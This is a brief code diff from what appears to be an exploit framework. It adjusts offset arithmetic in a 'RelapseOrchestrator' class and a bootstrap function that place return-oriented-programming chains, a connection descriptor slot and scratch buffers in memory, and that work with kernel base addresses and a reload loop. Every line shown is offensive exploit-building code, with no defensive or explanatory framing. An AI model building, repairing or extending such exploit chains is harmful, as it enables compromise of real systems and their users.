@@ -113,12 +113,11 @@ class RelapseOrchestrator(RelapseStageMixin):
         self.tune = RELAPSE_TUNE
 
         buf_off = rop.N_BUF_RECV
-        base_buf_off = rop._sn['buf_recv']
         self.BUF = N + buf_off
         self.CONN_FD_LOC = self.BUF + 0x1000
         self.SCRATCH = self.BUF + 0x2000
-        self.CHAIN_A = N + base_buf_off + 0x7E90
-        self.CHAIN_B = N + base_buf_off + 0x41E90
+        self.CHAIN_A = N + buf_off + 0x7E90
+        self.CHAIN_B = N + buf_off + 0x41E90
         self._next_dest = 'B'
 
     def kaddr(self, rva):
@@ -933,9 +932,8 @@ class RelapseOrchestrator(RelapseStageMixin):
 def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko):
     """Bootstrap chain: echo test + reload_loop into CHAIN_B."""
     buf_off = rop.N_BUF_RECV
-    base_buf_off = rop._sn['buf_recv']
     BUF = N + buf_off
-    CHAIN_B = N + base_buf_off + 0x41E90
+    CHAIN_B = N + buf_off + 0x41E90
     RELOAD_SIZE = 0xC000
     CONN_FD_LOC = BUF + 0x1000
 
